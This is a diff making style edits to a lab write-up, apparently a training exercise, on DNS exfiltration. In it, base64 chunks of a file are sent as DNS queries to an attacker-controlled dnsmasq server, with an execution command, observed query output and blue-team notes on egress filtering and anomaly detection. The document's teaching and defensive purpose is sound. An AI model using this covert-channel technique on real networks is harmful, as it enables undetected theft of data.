@@ -7,9 +7,9 @@ base64-encoded, sanitized, split into numbered chunks, and each chunk is sent as
 a DNS query to a server under the attacker's control (`192.168.100.24:53`,
 dnsmasq with query logging).
 
-## Phase 1 — Tool preparation (Kali)
+## Phase 1. Tool preparation (Kali)
 
-`exfil.sh` — bash script written for this case:
+`exfil.sh`: bash script written for this case:
 
 ```bash
 #!/bin/bash
@@ -38,17 +38,17 @@ o8h0OzjeFAd7nFWTjNoMOAaq5+jx6IxlnuN8jt8tNnxryOYc2/+TluWciWORtBG8bYKrhYBAj+dS0tHx
 ```
 
 Note: the file content itself was produced with `head -c 500 /dev/urandom | base64 -w0`,
-so the exfiltration carries base64-of-base64 — irrelevant for the mechanics, and it
+so the exfiltration carries base64-of-base64 (irrelevant for the mechanics), and it
 makes the chunks look even more random.
 
-## Phase 2 — Execution
+## Phase 2. Execution
 
 ```
 bash exfil.sh
 ```
 
-Every chunk becomes one DNS A-query. Observed output (dig), chunks 0–12 — 13 queries
-in ~2 seconds. Server answers `REFUSED` (lab dnsmasq has no upstream configured) —
+Every chunk becomes one DNS A-query. Observed output (dig): chunks 0–12, 13 queries
+in ~2 seconds. Server answers `REFUSED` (lab dnsmasq has no upstream configured), but
 the queries are still logged on the receiving side, which is all the exfiltration needs:
 
 ```
@@ -59,7 +59,7 @@ the queries are still logged on the receiving side, which is all the exfiltratio
 ;; WHEN: Tue Nov 17 18:04:30 EST 2026
 ```
 
-(Representative capture — chunks 0, 6, 12 of 13: [`iocs/dig-output.txt`](iocs/dig-output.txt); all queries share the same structure, ~2s total)
+(Representative capture, chunks 0, 6, 12 of 13: [`iocs/dig-output.txt`](iocs/dig-output.txt); all queries share the same structure, ~2s total)
 
 ## Why it worked
 
@@ -68,11 +68,11 @@ port 53 toward an unauthorized server (`192.168.100.24`) without being forced
 through monitored recursive resolvers.
 
 **Insufficient DNS anomaly monitoring.** No controls were in place to detect
-unusual DNS patterns — abnormally long subdomains, high entropy, base64-looking
-labels — so the burst of covert queries produced zero alerts.
+unusual DNS patterns (abnormally long subdomains, high entropy, base64-looking
+labels), so the burst of covert queries produced zero alerts.
 
 ## Notes for the blue side
 
 Add egress filtering (force all DNS through the internal resolver) and SIEM
-detection rules for DNS anomalies — because if L1 is not monitoring
+detection rules for DNS anomalies, because if L1 is not monitoring
 `wazuh-archives-*`, this attack stays invisible.
